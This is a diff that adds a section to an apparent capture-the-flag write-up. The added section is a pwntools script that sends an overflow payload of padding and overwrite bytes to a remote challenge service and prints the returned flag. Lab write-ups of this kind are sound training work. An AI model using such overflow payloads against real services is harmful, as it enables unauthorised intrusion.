@@ -300,6 +300,16 @@ grep '2024-02-19 04:0' bash_history.txt
 #          2024-02-19 04:00:14, whoami, ./setup
 ```
 
+## 24. Getting Started
+
+```python
+payload = b'A'*32 + b'I'*8 + b'B'*8 + b'\n'
+r = remote('<ip>', <port>)
+r.recvuntil(b'>>')
+r.sendline(payload)
+print(r.recvline_contains(b'HTB').decode())
+```
+
 ## Verification
 
 All thirteen scenarios were solved against the assigned arena instances and the flags were accepted by the CTF platform.
